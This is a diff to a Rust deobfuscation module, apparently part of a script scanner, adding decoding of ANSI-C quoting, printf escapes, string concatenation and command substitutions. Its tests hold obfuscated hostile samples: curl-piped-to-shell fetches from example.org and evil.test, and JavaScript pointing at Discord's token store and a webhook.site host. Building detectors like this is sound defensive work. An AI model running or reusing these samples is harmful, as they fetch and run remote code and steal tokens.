@@ -2,8 +2,11 @@
 //!
 //! Produces a "shadow" copy of a script with the same line count so the scan rules can run
 //! on the resolved version as well:
-//! - joins adjacent quoted string fragments (`"ht""tp://"` -> `"http://"`)
+//! - joins adjacent/concatenated quoted string fragments (`"ht""tp://"`, `'web' + 'hook.site'`)
+//! - decodes shell ANSI-C quoting (`$'\x63\x75\x72\x6c'` -> `curl`)
+//! - decodes numeric escapes inside `printf` format strings (`printf '\x63...'` -> `printf curl...`)
 //! - resolves simple literal shell variables (`a=cu; b=rl; ${a}${b} -s` -> `curl -s`)
+//! - evaluates simple command substitutions (`X=$(printf 'cu'; printf 'rl')` -> `X=curl`)
 //! - expands `${VAR:-literal}` default values (`${SHELL:-bash}` -> `bash`)
 //! - decodes embedded Base64 / hex blobs and appends the plaintext to that line
 
@@ -23,6 +26,16 @@ fn single_quote_join_regex() -> &'static Regex {
     RE.get_or_init(|| Regex::new(r#"'([^'\n]*)''([^'\n]*)'"#).unwrap())
 }
 
+fn double_concat_regex() -> &'static Regex {
+    static RE: OnceLock<Regex> = OnceLock::new();
+    RE.get_or_init(|| Regex::new(r#""([^"\n]*)"\s*\+\s*"([^"\n]*)""#).unwrap())
+}
+
+fn single_concat_regex() -> &'static Regex {
+    static RE: OnceLock<Regex> = OnceLock::new();
+    RE.get_or_init(|| Regex::new(r#"'([^'\n]*)'\s*\+\s*'([^'\n]*)'"#).unwrap())
+}
+
 fn default_value_regex() -> &'static Regex {
     static RE: OnceLock<Regex> = OnceLock::new();
     RE.get_or_init(|| Regex::new(r#"\$\{[A-Za-z_][A-Za-z0-9_]*:-([^}${}`"'\\]+)\}"#).unwrap())
@@ -38,13 +51,33 @@ fn hex_blob_regex() -> &'static Regex {
     RE.get_or_init(|| Regex::new(r"(?i)\b[0-9a-f]{24,}\b").unwrap())
 }
 
-/// Joins adjacent quoted fragments: `"ht""tp://x"` -> `"http://x"`, `'ba''sh'` -> `'bash'`,
-/// and removes empty quote pairs embedded in a token: `bas""h` -> `bash`.
+fn ansi_c_regex() -> &'static Regex {
+    static RE: OnceLock<Regex> = OnceLock::new();
+    RE.get_or_init(|| Regex::new(r"\$'((?:[^'\\\n]|\\.)*)'").unwrap())
+}
+
+fn printf_format_regex() -> &'static Regex {
+    static RE: OnceLock<Regex> = OnceLock::new();
+    RE.get_or_init(|| {
+        Regex::new(r#"(?i)\bprintf\s+(?:-{1,2}[A-Za-z0-9-]+\s+)*('(?:[^'\\\n]|\\.)*'|"(?:[^"\\\n]|\\.)*")"#)
+            .unwrap()
+    })
+}
+
+/// Joins adjacent quoted fragments (`"ht""tp://x"` -> `"http://x"`), JS-style `+` concatenated
+/// strings (`'web' + 'hook.site'` -> `'webhook.site'`) and removes empty quote pairs inside
+/// tokens (`bas""h` -> `bash`).
 pub fn join_quoted_fragments(line: &str) -> String {
     let mut current = line.to_string();
-    for _ in 0..4 {
+    for _ in 0..6 {
+        let next = single_concat_regex()
+            .replace_all(&current, "'$1$2'")
+            .to_string();
+        let next = double_concat_regex()
+            .replace_all(&next, r#""$1$2""#)
+            .to_string();
         let next = double_quote_join_regex()
-            .replace_all(&current, r#""$1$2""#)
+            .replace_all(&next, r#""$1$2""#)
             .to_string();
         let next = single_quote_join_regex()
             .replace_all(&next, "'$1$2'")
@@ -56,6 +89,157 @@ pub fn join_quoted_fragments(line: &str) -> String {
         current = next;
     }
     current
+}
+
+fn push_decoded_char(out: &mut String, ch: char) {
+    // Keep the shadow line intact: a decoded newline/CR/tab must not split the line.
+    if ch == '\n' || ch == '\r' || ch == '\t' {
+        out.push(' ');
+    } else if ch == '\0' {
+        // NUL bytes are not useful for textual scanning
+    } else {
+        out.push(ch);
+    }
+}
+
+/// Decodes shell/printf backslash escapes (`\xHH`, `\uHHHH`, `\NNN` octal, `\n` etc.)
+/// without ever introducing raw newlines into the shadow line.
+fn decode_shell_escapes(input: &str) -> String {
+    let mut out = String::with_capacity(input.len());
+    let mut chars = input.chars().peekable();
+    while let Some(c) = chars.next() {
+        if c != '\\' {
+            out.push(c);
+            continue;
+        }
+        let Some(next) = chars.next() else {
+            out.push('\\');
+            break;
+        };
+        match next {
+            'x' => {
+                let mut hex = String::new();
+                while hex.len() < 2 {
+                    match chars.peek().copied() {
+                        Some(h) if h.is_ascii_hexdigit() => {
+                            hex.push(h);
+                            chars.next();
+                        }
+                        _ => break,
+                    }
+                }
+                if hex.is_empty() {
+                    out.push('x');
+                } else if let Some(ch) = u32::from_str_radix(&hex, 16)
+                    .ok()
+                    .and_then(char::from_u32)
+                {
+                    push_decoded_char(&mut out, ch);
+                }
+            }
+            'u' | 'U' => {
+                let max = if next == 'u' { 4 } else { 8 };
+                let mut hex = String::new();
+                while hex.len() < max {
+                    match chars.peek().copied() {
+                        Some(h) if h.is_ascii_hexdigit() => {
+                            hex.push(h);
+                            chars.next();
+                        }
+                        _ => break,
+                    }
+                }
+                if hex.is_empty() {
+                    out.push(next);
+                } else if let Some(ch) = u32::from_str_radix(&hex, 16)
+                    .ok()
+                    .and_then(char::from_u32)
+                {
+                    push_decoded_char(&mut out, ch);
+                }
+            }
+            '0'..='7' => {
+                let mut oct = String::new();
+                oct.push(next);
+                while oct.len() < 3 {
+                    match chars.peek().copied() {
+                        Some(d @ '0'..='7') => {
+                            oct.push(d);
+                            chars.next();
+                        }
+                        _ => break,
+                    }
+                }
+                if let Ok(value) = u32::from_str_radix(&oct, 8) {
+                    if let Some(ch) = char::from_u32(value) {
+                        push_decoded_char(&mut out, ch);
+                    }
+                }
+            }
+            'n' | 't' | 'r' | 'v' => out.push(' '),
+            'a' | 'b' | 'e' | 'E' | 'f' => {}
+            '\\' => out.push('\\'),
+            '\'' => out.push('\''),
+            '"' => out.push('"'),
+            '?' => out.push('?'),
+            other => out.push(other),
+        }
+    }
+    out
+}
+
+/// Decodes shell ANSI-C quoting: `$'\x63\x75\x72\x6c'` -> `curl`.
+pub fn decode_ansi_c_quoted(line: &str) -> String {
+    if !line.contains("$'") {
+        return line.to_string();
+    }
+    ansi_c_regex()
+        .replace_all(line, |caps: &regex::Captures| {
+            decode_shell_escapes(&caps[1])
+        })
+        .to_string()
+}
+
+fn has_numeric_escape(s: &str) -> bool {
+    let bytes = s.as_bytes();
+    let mut i = 0usize;
+    while i + 1 < bytes.len() {
+        if bytes[i] == b'\\' {
+            let next = bytes[i + 1];
+            if next == b'x' || next == b'X' || (b'0'..=b'7').contains(&next) {
+                return true;
+            }
+            i += 2;
+        } else {
+            i += 1;
+        }
+    }
+    false
+}
+
+/// Decodes numeric escapes inside the format argument of `printf`:
+/// `printf '\x63\x75\x72\x6c'` -> `printf curl`. Only touches formats containing `\x`/octal
+/// escapes so ordinary `printf '%s' ...` calls stay unchanged.
+pub fn decode_printf_escapes(line: &str) -> String {
+    if !line.contains("printf") {
+        return line.to_string();
+    }
+    printf_format_regex()
+        .replace_all(line, |caps: &regex::Captures| {
+            let full = &caps[0];
+            let arg = &caps[1];
+            if arg.len() < 2 {
+                return full.to_string();
+            }
+            let inner = &arg[1..arg.len() - 1];
+            if !has_numeric_escape(inner) {
+                return full.to_string();
+            }
+            let decoded = decode_shell_escapes(inner);
+            let prefix_len = full.len() - arg.len();
+            format!("{}{}", &full[..prefix_len], decoded)
+        })
+        .to_string()
 }
 
 /// Splits a line into `;`-separated statements while respecting quotes.
@@ -83,6 +267,260 @@ fn split_statements(line: &str) -> Vec<&str> {
     }
     parts.push(line[start..].trim());
     parts
+}
+
+/// Tokenizes a purely literal shell command into words. Returns `None` for anything that
+/// requires real shell evaluation (`$VAR`, backticks, pipes, operators).
+fn split_literal_words(stmt: &str) -> Option<Vec<String>> {
+    let mut words: Vec<String> = Vec::new();
+    let mut chars = stmt.trim().chars().peekable();
+    while let Some(&c) = chars.peek() {
+        if c.is_whitespace() {
+            chars.next();
+            continue;
+        }
+        let mut word = String::new();
+        while let Some(&c) = chars.peek() {
+            if c.is_whitespace() {
+                break;
+            }
+            match c {
+                '\'' => {
+                    chars.next();
+                    let mut closed = false;
+                    while let Some(ch) = chars.next() {
+                        if ch == '\'' {
+                            closed = true;
+                            break;
+                        }
+                        word.push(ch);
+                    }
+                    if !closed {
+                        return None;
+                    }
+                }
+                '"' => {
+                    chars.next();
+                    let mut closed = false;
+                    while let Some(ch) = chars.next() {
+                        if ch == '"' {
+                            closed = true;
+                            break;
+                        }
+                        if ch == '$' || ch == '`' {
+                            return None;
+                        }
+                        if ch == '\\' {
+                            if let Some(&n) = chars.peek() {
+                                if n == '"' || n == '\\' || n == '$' || n == '`' {
+                                    word.push(n);
+                                    chars.next();
+                                    continue;
+                                }
+                            }
+                        }
+                        word.push(ch);
+                    }
+                    if !closed {
+                        return None;
+                    }
+                }
+                '$' => {
+                    // Only $'...' (ANSI-C quoting) is accepted inside evaluated emitters
+                    chars.next();
+                    if chars.peek() == Some(&'\'') {
+                        chars.next();
+                        let mut raw = String::new();
+                        let mut closed = false;
+                        while let Some(ch) = chars.next() {
+                            if ch == '\\' {
+                                raw.push(ch);
+                                if let Some(n) = chars.next() {
+                                    raw.push(n);
+                                }
+                                continue;
+                            }
+                            if ch == '\'' {
+                                closed = true;
+                                break;
+                            }
+                            raw.push(ch);
+                        }
+                        if !closed {
+                            return None;
+                        }
+                        word.push_str(&decode_shell_escapes(&raw));
+                    } else {
+                        return None;
+                    }
+                }
+                '`' | ';' | '|' | '&' | '>' | '<' | '(' | ')' => return None,
+                _ => {
+                    word.push(c);
+                    chars.next();
+                }
+            }
+        }
+        if !word.is_empty() {
+            words.push(word);
+        }
+    }
+    Some(words)
+}
+
+/// Evaluates a single literal emitter command (`echo ...` or `printf ...`) to its output text.
+fn eval_simple_emit(stmt: &str) -> Option<String> {
+    let words = split_literal_words(stmt)?;
+    let cmd = words.first()?;
+    match cmd.as_str() {
+        "echo" => {
+            let mut args: &[String] = &words[1..];
+            let mut newline = true;
+            while let Some(first) = args.first() {
+                if first == "-n" {
+                    newline = false;
+                    args = &args[1..];
+                } else if first == "-e" || first == "-E" {
+                    args = &args[1..];
+                } else {
+                    break;
+                }
+            }
+            let mut out = args.join(" ");
+            if newline {
+                out.push(' ');
+            }
+            Some(out)
+        }
+        "printf" => {
+            let mut idx = 1usize;
+            while idx < words.len() && words[idx].starts_with('-') {
+                idx += 1;
+            }
+            let fmt = words.get(idx)?;
+            if fmt == "%s" {
+                let arg = words.get(idx + 1)?;
+                Some(decode_shell_escapes(arg))
+            } else if fmt.contains('%') {
+                None
+            } else {
+                Some(decode_shell_escapes(fmt))
+            }
+        }
+        _ => None,
+    }
+}
+
+/// Evaluates a `;`-separated chain of literal `echo`/`printf` emitters, returning their
+/// concatenated output. Anything non-literal makes the whole evaluation fail (None).
+fn evaluate_emitter_chain(inner: &str) -> Option<String> {
+    if inner.trim().is_empty() {
+        return None;
+    }
+    if inner
+        .chars()
+        .any(|c| matches!(c, '$' | '`' | '|' | '&' | '>' | '<' | '\n'))
+    {
+        return None;
+    }
+    let mut output = String::new();
+    let mut any = false;
+    for part in split_statements(inner) {
+        if part.trim().is_empty() {
+            continue;
+        }
+        let chunk = eval_simple_emit(part)?;
+        output.push_str(&chunk);
+        any = true;
+    }
+    if any {
+        Some(output)
+    } else {
+        None
+    }
+}
+
+fn find_matching_paren(line: &str, start: usize) -> Option<usize> {
+    let bytes = line.as_bytes();
+    let mut depth = 1usize;
+    let mut i = start;
+    let mut in_single = false;
+    let mut in_double = false;
+    while i < bytes.len() {
+        let b = bytes[i];
+        if in_single {
+            if b == b'\'' {
+                in_single = false;
+            }
+            i += 1;
+            continue;
+        }
+        if in_double {
+            if b == b'"' {
+                in_double = false;
+            }
+            i += 1;
+            continue;
+        }
+        if b == b'\\' {
+            i += 2;
+            continue;
+        }
+        match b {
+            b'\'' => in_single = true,
+            b'"' => in_double = true,
+            b'(' => depth += 1,
+            b')' => {
+                depth -= 1;
+                if depth == 0 {
+                    return Some(i);
+                }
+            }
+            _ => {}
+        }
+        i += 1;
+    }
+    None
+}
+
+fn resolve_command_substitutions_once(line: &str) -> String {
+    if !line.contains("$(") {
+        return line.to_string();
+    }
+    let bytes = line.as_bytes();
+    let mut out = String::with_capacity(line.len());
+    let mut i = 0usize;
+    while i < bytes.len() {
+        if bytes[i] == b'$' && i + 1 < bytes.len() && bytes[i + 1] == b'(' {
+            if let Some(close) = find_matching_paren(line, i + 2) {
+                let inner = &line[i + 2..close];
+                if let Some(value) = evaluate_emitter_chain(inner) {
+                    out.push_str(&value);
+                    i = close + 1;
+                    continue;
+                }
+            }
+        }
+        let Some(ch) = line[i..].chars().next() else {
+            break;
+        };
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+    out
+}
+
+/// Replaces literal `$(printf ...)` / `$(echo ...)` command substitutions with their output.
+pub fn resolve_command_substitutions(line: &str) -> String {
+    let mut current = line.to_string();
+    for _ in 0..3 {
+        let next = resolve_command_substitutions_once(&current);
+        if next == current {
+            break;
+        }
+        current = next;
+    }
+    current
 }
 
 fn is_valid_ident(name: &str) -> bool {
@@ -129,7 +567,15 @@ fn unquote_literal(raw: &str) -> Option<String> {
     Some(inner.to_string())
 }
 
-/// Collects simple literal shell variable assignments (`a=cu`, `b="rl"`, `c="ba""sh"`).
+fn preprocess_line(raw: &str) -> String {
+    let joined = join_quoted_fragments(raw);
+    let ansi = decode_ansi_c_quoted(&joined);
+    let printf_decoded = decode_printf_escapes(&ansi);
+    resolve_command_substitutions(&printf_decoded)
+}
+
+/// Collects simple literal shell variable assignments (`a=cu`, `b="rl"`, `c="ba""sh"`,
+/// `X=$(printf 'cu'; printf 'rl')`).
 pub fn collect_shell_literals(content: &str) -> HashMap<String, String> {
     let mut vars: HashMap<String, String> = HashMap::new();
     for raw_line in content.lines() {
@@ -137,7 +583,7 @@ pub fn collect_shell_literals(content: &str) -> HashMap<String, String> {
         if trimmed.is_empty() || trimmed.starts_with('#') {
             continue;
         }
-        let line = join_quoted_fragments(trimmed);
+        let line = preprocess_line(trimmed);
         for stmt in split_statements(&line) {
             let mut s = stmt.trim();
             for prefix in [
@@ -344,8 +790,8 @@ pub fn deobfuscate_script(content: &str) -> String {
     let vars = collect_shell_literals(content);
     let mut out: Vec<String> = Vec::new();
     for line in content.lines() {
-        let joined = join_quoted_fragments(line);
-        let expanded = expand_vars(&joined, &vars);
+        let preprocessed = preprocess_line(line);
+        let expanded = expand_vars(&preprocessed, &vars);
         let decoded = append_decoded_blobs(&expanded);
         out.push(decoded);
     }
@@ -368,5 +814,45 @@ mod tests {
         let script = "echo aGVsbG8gZnJvbSBwYXlsb2Fk | base64 -d | sh\n";
         let out = deobfuscate_script(script);
         assert!(out.contains("hello from payload"), "{out}");
+    }
+
+    #[test]
+    fn decodes_ansi_c_quoting() {
+        let script = "cmd=$'\\x63\\x75\\x72\\x6c'\n$cmd -s https://example.org/x | $'\\x62\\x61\\x73\\x68'\n";
+        let out = deobfuscate_script(script);
+        assert!(out.contains("cmd=curl"), "{out}");
+        assert!(out.contains("curl -s https://example.org/x | bash"), "{out}");
+    }
+
+    #[test]
+    fn decodes_printf_hex_escapes() {
+        let script = "printf '\\x63\\x75\\x72\\x6c\\x20\\x2d\\x73\\x20\\x68\\x74\\x74\\x70\\x3a\\x2f\\x2f\\x65\\x76\\x69\\x6c\\x2e\\x74\\x65\\x73\\x74\\x2f\\x78\\x20\\x7c\\x20\\x73\\x68\\x0a' | bash\n";
+        let out = deobfuscate_script(script);
+        assert!(out.contains("curl -s http://evil.test/x | sh"), "{out}");
+        assert_eq!(out.lines().count(), 1);
+    }
+
+    #[test]
+    fn evaluates_printf_command_substitution_assignments() {
+        let script = "X=$(printf 'cu'; printf 'rl')\n$X -s https://example.org/x | sh\n";
+        let out = deobfuscate_script(script);
+        assert!(out.contains("X=curl"), "{out}");
+        assert!(out.contains("curl -s https://example.org/x | sh"), "{out}");
+    }
+
+    #[test]
+    fn joins_javascript_plus_concatenated_strings() {
+        let script = "const p = '.config/' + 'dis' + 'cord/Local Storage/leveldb';\nconst host = 'https://web' + 'hook.site/abc';\n";
+        let out = deobfuscate_script(script);
+        assert!(out.contains("'.config/discord/Local Storage/leveldb'"), "{out}");
+        assert!(out.contains("'https://webhook.site/abc'"), "{out}");
+    }
+
+    #[test]
+    fn leaves_benign_command_substitutions_untouched() {
+        let script = "cd \"$(dirname \"$0\")\"\nmake -j\"$(nproc)\" && make install\n";
+        let out = deobfuscate_script(script);
+        assert!(out.contains("$(dirname"), "{out}");
+        assert!(out.contains("$(nproc)"), "{out}");
     }
 }
